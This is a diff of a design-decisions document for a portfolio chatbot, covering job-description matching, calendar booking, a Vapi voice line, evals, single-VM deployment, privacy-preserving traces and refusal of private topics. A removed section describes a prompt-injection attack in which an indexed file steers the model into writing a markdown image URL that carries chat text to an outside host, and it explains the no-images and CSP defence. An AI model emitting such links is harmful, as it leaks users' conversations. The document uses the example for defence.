+- **Choice:** Two model calls with a search between them. The first lists what the job description asks for. The second gives a verdict for each point and the numbers of the passages it used. The server keeps "backed" or "partly" only when a number belongs to a passage that was found for that point ([the steps](ARCHITECTURE.md#a-job-description-step-by-step)).
 - **Rejected:**
   - One call with my resume in the prompt. It could claim anything, and there would be nothing to check it against.
   - Links written by the model, because it can make up a path. The server makes them from the passages.
-  - A score in percent. I could not say what 73% means, but I can show 5 of 8 points and their files.
+  - A score in percent. I could not say what 73% means, but I can show 6 of 8 points and their files.
   - One model call per point, which is eight calls for one visitor.
-- **A passage needs one of the words of the point.** The search always finds something, for Kafka too, and a model that gets a passage about something close is tempted to call it "partly".
+- **Why a passage needs a word of the point in it:** The search always finds something, for Kafka too, and a model that gets a text about something close is tempted to call it "partly".
 - **The pasted text is not trusted.** An order in it can become a point at most, and a point without a passage is never backed. The second call does not see the text at all.
-- **Small enough for the shared budget.** The gateway gives Diablo 20,000 tokens a minute and counts a request as its characters divided by 4 plus `max_tokens`. With the largest text and eight points a match counts about 9,800, so two fit into the same minute. A test in `test_match_api.py` keeps it that way. That is why a passage is cut to 500 characters and a point gets three.
-- **Not in the chat's numbers.** The counts and times on the metrics page are about chat answers, so a match only leaves a trace of its own.
+- **Cost:** The server can check that a passage belongs to the point, but not that the model read it correctly, so every point shows its files. A match with the largest text counts as about 9,800 of my 20,000 tokens a minute at the gateway, so two fit into the same minute.
 
-## Voice: Vapi custom LLM, secret required
+### Booking: IST only, look up and book, nothing else
 
-- **Choice:** `POST /chat/completions` speaks OpenAI's format for Vapi's custom LLM. It needs `VAPI_SECRET` as `Authorization: Bearer` or `X-Vapi-Secret`; with no secret configured every request is 401, so it fails closed. Bad or oversized input gets a short spoken line with HTTP 200, never a 500. There is one streaming path and nothing is spoken twice.
-- **What Vapi's docs say** (checked 2026-12-14, the custom-llm pages and the assistant API reference): Vapi sends the custom-llm credential's key in the `Authorization` header; `model.headers` may carry custom headers but not `Authorization`; `artifactPlan.recordingEnabled` defaults to true; the custom LLM model has no `metadata` or `toolCallParameters`; `model.url` is the OpenAI client's base URL.
-- **So:** `vapi_setup.py` sets `model.url` to `PUBLIC_URL`, puts the secret in `model.headers` as `X-Vapi-Secret`, turns recording off, and sets no server URL and no prompt or tools on Vapi's side. The server also accepts the secret as a Bearer key in case it is set as the credential instead.
+- **Choice:** Chat and voice can look up free times and book one, always in IST. On the web the server answers "I'd like to book a call" and "is 4 pm free tomorrow?" by itself, without the model.
+- **Rejected:** Cancelling and moving a meeting in the chat (the email from Cal.com has links for both). Other time zones (one zone leaves less to get wrong).
+- **Why without the model:** Of two answers that took 7.4 s and 8.9 s on 26 December 2026, the calendar needed at most 0.6 s. The model spent the rest listing times that the form shows anyway. Once it also answered "Is 4 pm free tomorrow?" by copying its last reply, without looking.
+- **Cost:** The patterns take only plain messages. Everything else still goes to the model.
 
-## Booking: IST only, look up and book, nothing else
+### Voice: Vapi custom LLM, secret required
 
-- **Choice:** Chat and voice have two calendar tools, availability and book. Cancel, reschedule and list are not offered; the visitor uses the links in the Cal.com confirmation email. Everything is pinned to IST (Asia/Kolkata), and dates run from today up to 60 days ahead.
-- **Rejected:** Cancel and reschedule by chat, and a time zone parameter.
-- **Why:** Cal.com already sends these links, so chat and voice have less to get wrong. One time zone removes a class of date mistakes.
-- **Without a key:** the calendar routes return 503 "Booking is unavailable right now.", the prompt says meetings cannot be booked, the calendar tools are not offered, and the status page shows booking off. Cal.com's error bodies go to the log without email addresses, never to the visitor.
+- **Choice:** `POST /chat/completions` speaks OpenAI's format for Vapi's custom LLM. It needs a shared secret, and without one configured every request is refused. Problems are spoken with status 200, because an error code would end the call.
+- **Why a header of its own:** Vapi's docs (read on 14 December 2026) say that `model.headers` may not carry `Authorization`, so my setup script sends the secret as `X-Vapi-Secret`. It also turns recording off, which is on by default there.
+- **Cost:** A caller gets no sources. The line is experimental.
 
-## No images in rendered answers
+## Evals
 
-- **Choice:** The chat renders model answers as Markdown but never as `<img>`; an image becomes its alt text. Links render only for http, https and mailto and open with `rel="noopener noreferrer"`. The served page sends `Content-Security-Policy: img-src 'self' data:` as a second layer.
-- **Rejected:** Rendering Markdown as is.
-- **Why:** Answers are built from text in indexed repos. A file could steer the model into writing `![x](https://host/?q=<chat text>)`, and the browser would fetch that URL without a click and leak the conversation.
+### Eval: a pinned corpus, a tune and holdout split, intervals
 
-## One VM with Compose, not a Hugging Face Space
+- **Choice:** The eval has an index of its own with my repos at fixed commits. I tune on one part of the questions and check on the other, and every hit rate has a Wilson 95% interval. CI fails when the holdout drops under [fixed minimums](TESTING.md#the-gate).
+- **Rejected:** Running it against the live index (that changes with every push, so the numbers would too). Tuning on all questions.
+- **Cost:** The pinned repos get old. Eight repos that the live index has are not in it (llm-gateway, sasta-ollama, kyrosaga, Typeahead-System, Khaao, razor_pay-hackathon, CSES-BOOKMARKER and wisecow), because old and new numbers can be compared only while it stays the same.
 
-- **Choice:** Diablo and the gateway run on one Oracle Cloud ARM VM with Docker Compose, as two Compose projects. The gateway's Caddy owns ports 80 and 443 and serves both, each on its own host name. Diablo's app, Postgres and Qdrant run in their own project next to it.
+### Groundedness is lexical
+
+- **Choice:** `eval.answers` counts a sentence as supported when most of its words are in one of the passages that were found. In CI it runs the whole answer path against the mock model.
+- **Rejected:** A model as the judge in CI (no test may call a paid model). It is an option that I can start by hand.
+- **Cost:** It cannot see a wrong statement that is made of the right words. In CI it only shows that the parts work together.
+
+## Server
+
+### One VM with Compose, not a Hugging Face Space
+
+- **Choice:** Diablo and the gateway run on one free Oracle Cloud ARM server, as two Docker Compose projects behind one Caddy ([the picture](ARCHITECTURE.md#where-it-runs)).
 - **Moved from:** A Hugging Face Space with a hosted Qdrant and a hosted Postgres.
-- **Why:** I wanted one VM and one domain for both services, and the Space is reused for something else. It also removes two outside accounts (Qdrant Cloud and a hosted Postgres) and the Space's lack of a lasting disk.
-- **Note:** The first fill of the index is a separate step (`scripts/first-index.sh`) because `/ready` fails on an empty collection.
-- **Networks:** Only Caddy and Diablo's app share the `edge` network. The gateway is not on it: Diablo calls the gateway through a second Caddy listener, so the gateway sees the address Caddy writes into `X-Forwarded-For` and not one the caller chose. Prometheus and Diablo's app share a `monitor` network, and Prometheus gets a separate `METRICS_TOKEN`, not the admin key.
+- **Why:** One machine and one domain for both, two accounts less, and a disk that stays, which a Space does not have.
+- **Cost:** When this machine is down, both sites are down.
 
-## Deployment
+### Deployment
 
-How a commit reaches the VM is in [DEPLOYMENT.md](DEPLOYMENT.md). These are the choices behind it.
+How a commit gets to the server is in [DEPLOYMENT.md](DEPLOYMENT.md). These are the choices behind it.
 
-- **Build once in CI, pull by digest on the server.**
-  - *Choice:* CI builds the image once on a native arm64 runner, scans that exact image, and pushes it to ghcr.io. The server only pulls it by digest and starts it. `deploy.sh` refuses an image whose baked-in `GIT_SHA` is not the commit.
-  - *Rejected:* Building on the server, which is what I did first. It took about 5 minutes and used the server's CPU while the site was serving, the bytes that ran were not the bytes that were scanned, and a rollback only worked while an old image was still on the disk.
-  - *Note:* The images are public, so the server needs no registry login. They hold no secret.
-- **Push over ssh with a forced-command key.**
-  - *Choice:* GitHub Actions uses a key that can only run `vm-deploy diablo`. Each repo has its own key, so the Diablo key cannot deploy the gateway.
-  - *Rejected:* A pull agent on the server (one more thing to run and secure, and its result would not show in the workflow run). Kubernetes (far more machinery than one 12 GB machine with two small stacks needs). A personal ssh key in GitHub (it can do anything).
-  - *Why:* The workflow run shows the deploy, the check and the rollback in one place, and a leaked key can deploy only an image from my own registry path that is on `origin/main`.
-- **Replace in place, behind a health gate.** The new container has to be healthy and report the new version, or the old one comes back. The alternative was two copies side by side: on one machine they would share the same ports and database and use the memory I keep free.
-- **Caddy holds requests while the app is replaced,** and it closes an idle connection to the app before the app does. The settings and the reasons are the gateway's ([DECISIONS.md there](https://github.com/Raghavendra1729-cell/llm-gateway/blob/main/docs/DECISIONS.md#deployment)). Diablo's site block has its own copy of the four lines: if it borrowed them from the gateway's `Caddyfile`, Caddy could not start after a rollback of the gateway to a version without them, and both sites would be down.
-- **One host-wide lock, never backwards.** Both apps' `deploy.sh` take the same lock, because they share one Caddy and one Docker daemon. A commit older than the running one is refused unless I say `--allow-older`, so a re-run of an old workflow cannot replace a newer version.
-- **Deploy only from a push to this repo's `main`.** The deploy job is in `ci.yml` and needs every other job. I do not use a `workflow_run` trigger: it also matches a pull request from a fork whose branch is named `main`, and CI passing there would deploy the fork's code to my server.
-- **Postgres is dumped, Qdrant is rebuilt.** The dump runs every night and before a deploy that changes the migrations, and a copy goes to my Mac. Everything in Qdrant comes from GitHub and `backend/data/`, so a dump of it would only be a second copy.
+- **Build once in CI, pull by digest on the server.** CI builds the image, scans exactly that one and pushes it to ghcr.io. `deploy.sh` refuses an image that was not built from the commit it is asked to deploy.
+  - *Rejected:* Building on the server, which I did first. It took about 5 minutes of CPU while the site was serving, and what ran was not what had been scanned.
+  - *Note:* The images are public, so the server needs no login for them. They hold no secret.
+- **A deploy key that can run one command.** GitHub Actions connects over ssh with a key that can only run `vm-deploy diablo`. If the key leaks, it can deploy only an image from my registry whose commit is on `main`.
+  - *Rejected:* A program on the server that pulls new versions (one more thing to run, and its result would not show in the workflow). Kubernetes (far too much for one machine with two small apps). My own ssh key in GitHub (it can do anything).
+- **Replace in place, behind a health check.** The new container has to be healthy and report the new version, or the old one comes back.
+  - *Rejected:* Two copies side by side. On one machine they would share the ports and the database and use the memory I keep free.
+  - *Cost:* Nothing answers for a few seconds. Caddy holds the requests until then ([what a visitor notices](DEPLOYMENT.md#what-a-visitor-notices)).
+- **Caddy's settings for this are written twice.** Diablo's site block has its own copy of four lines from the gateway's `Caddyfile`. If it borrowed them, Caddy could not start after a rollback of the gateway to a version without them, and both sites would be down. The reasons for the settings are in the [gateway's DECISIONS.md](https://github.com/Raghavendra1729-cell/llm-gateway/blob/main/docs/DECISIONS.md#deployment).
+- **One lock for both apps, and never backwards.** They share one Caddy and one Docker, so only one deploys at a time. A commit older than the running one is refused, so an old workflow that is run again cannot replace a newer version.
+- **Only a push to `main` of this repo deploys.** The deploy is the last job of `ci.yml`.
+  - *Rejected:* A `workflow_run` trigger. It also matches a pull request from a fork whose branch is called `main`, and would deploy that code to my server.
+- **Postgres is dumped, Qdrant is rebuilt.** Everything in Qdrant comes from GitHub and can be read again. Postgres is dumped every night and before a deploy that changes its tables.
 
-The choices about the server itself, the free resources, Caddy and the monitoring are in the [gateway's DECISIONS.md](https://github.com/Raghavendra1729-cell/llm-gateway/blob/main/docs/DECISIONS.md#deployment).
+### A public host
 
-## Traces hold no visitor text
+- **Other websites cannot call the API from a browser** unless `ALLOWED_ORIGINS` lists them. Before, any page could make its visitors spend my model budget.
+- **`/metrics` needs a key,** and without one configured it is off. Prometheus has a token that opens nothing else.
+- **Errors of index jobs are only on the admin route,** because they can hold hostnames and addresses.
+- **Voice checks the secret before it reads the body,** so a stranger cannot make the server parse anything.
+- **A download from GitHub stops at the size cap while it runs,** because the length in the header can be missing or wrong.
 
-- **Choice:** Each answer stores a trace (stage timings, the chunks the model was given with their scores and whether each is listed as a source, tool calls with name, outcome and timing, provider, fallback flag, and an error code for failed chats) in Postgres in the background, kept 30 days. No message text, emails or IPs. Logs follow the same rule: visitor text appears only as its length and a short sha256 prefix, and tool calls log argument names only.
-- **Why:** Enough to debug "why did it answer that" and to draw latency and error counts on the status page, without keeping anything personal. A missing database never slows an answer.
+### Traces hold no visitor text
 
-## Private matters are refused before the model
+- **Choice:** Each answer leaves a trace in Postgres for 30 days: the times, the files that were found, the tool calls and who answered. The question, the answer, email addresses and IP addresses are not in it. A log line has only the length of a message and a short hash.
+- **Why:** That is enough to see why an answer was slow or used the wrong files, and nothing personal is kept.
+- **Cost:** I cannot read which questions went wrong. I have to ask them myself.
 
-- **Choice:** `check_guardrails` also refuses private matters before the model is called, with "That's not something I discuss about him." and a line on what Diablo can talk about.
-- **Rejected:** Exceptions for technical questions with a private word in them ("the health of a provider"). Every version also let some private questions through. So new patterns may only refuse more, and the prompt names the private matters too, for a question that no pattern catches.
-- **Which topics:** The patterns are word-boundary based, one named topic each in `PRIVATE_TOPICS`. Most need a reference to him (he, his, him, the candidate) anywhere in the message, in either order.
-  - pay (salary, CTC, compensation, stipend, expected package, "how much does he earn / is he paid / should we pay him")
-  - age and date of birth
-  - religion and caste, and politics
-  - health and disabilities
-  - relationship status, gender, orientation and nationality
-  - exact home or street address
-  - phone or address details of his family
-- **Why:** "what's his expected salary?" was answered "3000.00". Nothing in my notes says that. Retrieval had pulled the `salary` field of the Employee class from a school project (a `BigDecimal` with two decimals), and the small model read it as my pay. Other wordings happened to retrieve something else and were refused, so the prompt rule alone is not enough for a topic where a wrong answer is harmful.
-- **Who the question is about:** "he", "his", "him", "the candidate", "the student", "your" and "are/do/did you", or a word of his name. The name is read from the first line of `data/resume.md`. Recruiters use his name and often talk to Diablo as if it were him; "what is Linga's salary?" and "what is your salary?" went to the model before.
-- **The history too:** a private question in an earlier turn is left out of what the model sees, together with the replies after it, whatever those replies say. The history never gets the current message refused. An earlier version refused the whole request when the reply after such a turn was not the exact refusal sentence.
-- **Two filters:** Invisible format characters (zero-width spaces, soft hyphens, direction marks) are dropped before matching. The pattern list is the first filter, and the model's rule, to answer only from the sources and otherwise refuse, is the second.
-- **Kept narrow:** Text is lower-cased and its whitespace (including newlines) collapsed before matching.
-  - Only a code phrase right next to the sensitive word is exempt (`salary field`, `salary column`, `salary class`, `health check`, `health endpoint`, `/health`, `age-out`). So "his salary field in SGA-2" goes to the model but "what's his expected salary? also what api does he use" does not.
-  - "Is the internship paid?", payments, "how old is this project", pay-per-token, email and GitHub addresses, city, phone number and "single-threaded" are not refused.
-  - "Where does he live" is refused only with "exactly"; his city is in the notes.
+## The page
 
-## Two kinds of "no"
+### Chat UI: the answer and its sources
 
-- **Choice:** A private matter gets "That's not something I discuss about him." plus what Diablo can talk about. A question my notes and repos do not answer gets "I don't have that detail." plus "You could ask him directly" (and "or book a call with him" when booking is on). When the context covers the thing asked but not the detail ("is he open to a paid internship?"), the answer gives what is known and says which detail is missing. A repo that my notes know only by its GitHub description gets that description, a plain "he has not written more about it here" and the repo link.
-- **Rejected:** One sentence for both, which is what Diablo had. A recruiter could not tell "he keeps that private" from "nobody wrote it down", and "is he open to a paid internship?" was refused although my notes say what internship I am looking for.
-- **The kind of reply is a field.** `done.kind` says which it was, so the UI does not have to guess from an empty source list. It comes from comparing the whole reply with the canned sentences, not from finding a phrase in it: looking for phrases like "context does not" labelled "His resume lists Python, Java ... but the context does not say how many years" as `not_covered` and hid its sources.
+- **Choice:** The answer is plain serif text without a bubble, and under it is the list of files it came from. The rest is quiet: one blue, thin borders, little motion ([the look](../chat-ui/README.md#look)).
+- **Rejected:** The first theme with yellow, orange and black shadows. Everything on it was loud, so the answer did not stand out. Avatars, bouncing dots and a theme switch went too.
+- **Why:** A recruiter reads the answer, and an engineer checks the files. The font and the blue are the ones of my gateway page and the Sasta playground, so the three look related.
 
-## Frontend in TypeScript
+### Small choices
 
-- **Choice:** The chat UI is TypeScript with pages, components, hooks and one API client module. Streaming is a `fetch` with a ReadableStream SSE parser.
-- **Rejected:** `EventSource` (GET only, cannot send the chat body).
+- **The page is in TypeScript** and reads the answer with `fetch`, because the browser's `EventSource` can only send a GET.
+- **No call button on the page.** It would need Vapi's SDK, a public key and the microphone, so the page shows the phone number instead.
+- **Numbered SQL files and no Alembic.** There are four tables, and Alembic would be more code than the schema.
+- **At most 8 files are indexed at a time,** from the lookup to the write. With only the downloads limited, [Qdrant timed out](incidents.md#qdrant-timed-out-writing-a-large-repo).
 
-## Chat UI: the answer and its sources
+### Cut on purpose
 
-- **Choice:** The answer is serif prose (Source Serif 4) with no bubble, the question is a small box on the right, and under each answer is a list of the files it came from with repo, path, lines and the commit hash. Geist and Geist Mono for the rest, one ink blue accent (#1F3FE0), 1px borders, two radii. All colours and sizes are tokens in `index.css`, with a dark set that follows the system. Motion is kept to a few places, listed in the [UI README](../chat-ui/README.md#look).
-- **Rejected:** The earlier neo-brutalist theme (yellow, orange, black offset shadows). It made every element loud, so the answer was no louder than a badge, and it looked like a UI kit rather than something made for this app. Avatars, bouncing dots and a theme toggle were also cut.
-- **Why:** A recruiter reads the answer; an engineer checks the files. The source list is what an engineer looks at, so I kept the rest plain. Geist and the blue accent are shared with my gateway dashboard and the Sasta playground, so the three projects look related.
-
-## Chat UI: small calls
-
-- **Voice:** no call button in the browser. A web call would need the Vapi SDK, a public key in the bundle and a microphone prompt. If `/v1/status` has `features.voice_number`, the chat shows the number as a phone link and calls it experimental.
-- **Readiness is polled twice** (header dot and the composer's "waking up" line each call `/ready`, once a minute when up). Sharing it would need a context for one boolean; two cheap polls were simpler.
-- **The trace drawer and the mobile panel are one `Sheet` dialog**: focus moves in, Tab stays inside, Escape closes, and focus goes back to the opener.
-
-## The live index has repos the eval corpus does not
-
-- **Choice:** The live collection has repos that are not in the pinned `eval/corpus.yaml`: eight from `repos.yaml` (kyrosaga, Typeahead-System, Khaao, razor_pay-hackathon, CSES-BOOKMARKER, wisecow, llm-gateway and sasta-ollama) and the new public repos the worker finds by itself.
-- **Why:** I want recruiters to get answers about these from their READMEs, not only from a one-line GitHub description. I did not add them to the corpus because the eval numbers are only comparable while the corpus stays the same.
-
-## A public host
-
-- **CORS is off by default.** The built UI is served by the same app and the dev UI goes through the Vite proxy, so no other site needs to call the API from a browser. `ALLOWED_ORIGINS` lists any that should. Before, every origin was allowed, so any page could make its visitors' browsers spend my model budget.
-- **`/metrics` needs `ADMIN_KEY` or `METRICS_TOKEN` and is off without either.** Before, it was public when `ADMIN_KEY` was empty.
-- **The public index status has no error text.** A failed job's error can hold hostnames and URLs, so it stays on `/admin/jobs`; the public page only says `failed`.
-- **Voice checks the secret before reading the body,** so a caller without it cannot make the server parse anything.
-- **A GitHub file read stops at the size cap as the bytes arrive,** not by the length header, which a chunked or compressed response does not give truthfully.
-- **Booking is on only when `CAL_API_KEY` is set and `CAL_EVENT_TYPE_ID` is a number,** everywhere it is checked (prompt, tools, status page, `/ready`); before, the key alone turned it on and every booking then failed.
-- **Spoken answers lose markdown as they stream:** a link becomes its label and `**`, `__`, `#` and list markers are dropped even when a token cuts them in half, and the voice prompt asks for no links.
-
-## Cut on purpose
-
-- Conversations and messages tables, thumbs up and down: nobody logs in, and keeping visitor text is a privacy cost with no use.
-- A non-streaming chat endpoint: the web UI only uses the stream, and voice has its own route.
-- An `eval_runs` table: the status page reads the committed eval result file.
+- Saved conversations, and thumbs up and down: nobody logs in, and stored visitor text would be a risk with no use.
+- A chat endpoint without streaming: the page only uses the stream, and voice has its own route.
+- A table for eval runs: the status page reads the result file in the repo.
